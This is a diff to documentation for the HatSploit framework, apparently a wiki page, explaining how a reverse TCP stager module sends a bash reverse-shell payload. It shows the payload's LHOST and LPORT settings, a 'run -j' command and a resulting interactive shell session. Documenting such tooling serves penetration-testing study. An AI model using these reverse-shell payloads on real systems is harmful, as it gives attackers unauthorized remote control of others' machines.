@@ -42,9 +42,20 @@ Payload Options (unix/generic/bash_reverse_tcp):
 (hsf: exploit: Reverse TCP Stager)>
 ```
 
-As we can see, the module has pre-configured payload in it - `unix/generic/bash_reverse_tcp`. `unix/generic/bash_reverse_tcp` - payload that sends to target after getting a reverse shell.
+As we can see, the module has pre-configured payload in it - `unix/generic/bash_reverse_tcp`. `unix/generic/bash_reverse_tcp` - payload that intended to be sent to the target after getting a reverse shell connection.
 
-This how looks like module with `PAYLOAD` option. This means that the `PAYLOAD` option is not just an option, it is a switch that adds more functional to the module.
+As you can see, payload has its own options, they can be set by using `set` command (like module options).
+
+```
+Payload Options (unix/generic/bash_reverse_tcp):
+ 
+    Option    Value            Required    Description    
+    ------    -----            --------    -----------    
+    LHOST     192.168.2.110    yes         Local host.    
+    LPORT     8888             yes         Local port.
+```
+
+Lets run this module and wait for reverse shell connections, after connection will be accepted, module will send our configured payload to target.
 
 ```
 (hsf: exploit: Reverse TCP Stager)> run -j
@@ -68,5 +79,7 @@ sh -i
 sh: no job control in this shell
 sh-3.2$ 
 ```
+
+As you can see, after payload has been sent, session `0` was opened. This is an example of `reverse_tcp` payload, it just sent reverse tcp connection and HatSploit handled it and saved as a session.
 
 Learn about sessions - [[Sessions Management]]
